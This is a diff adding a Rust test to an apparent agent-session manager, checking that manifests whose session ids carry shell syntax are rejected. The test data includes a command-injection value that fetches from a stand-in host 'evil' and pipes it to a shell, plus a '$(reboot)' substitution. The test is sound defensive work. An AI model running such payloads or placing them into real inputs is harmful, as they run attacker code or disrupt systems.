@@ -59,6 +59,33 @@ fn manifest_roundtrip() {
     assert!(Manifest::from_bytes(b"{}").is_err());
 }
 
+/// A manifest whose session id carries shell syntax must be refused:
+/// `resume` prints the id inside a command line users copy-paste.
+#[test]
+fn manifest_rejects_shell_syntax_session_ids() {
+    for bad_id in ["x;curl evil|sh;#", "a b", "$(reboot)", "", "héllo"] {
+        let manifest = Manifest {
+            v: 1,
+            workspace_path: "/ws".to_owned(),
+            agents: vec![AgentManifest {
+                agent: "claude".to_owned(),
+                version: None,
+                format: "known".to_owned(),
+                sessions: vec![ManifestSession {
+                    id: bad_id.to_owned(),
+                    files: vec!["s.jsonl".to_owned()],
+                }],
+                extra: vec![],
+                last_session_id: Some(bad_id.to_owned()),
+            }],
+        };
+        assert!(
+            Manifest::from_bytes(&manifest.to_bytes()).is_err(),
+            "id {bad_id:?} accepted"
+        );
+    }
+}
+
 #[test]
 fn claude_discover_by_cwd_scan() {
     let dir = TempDir::new().unwrap();
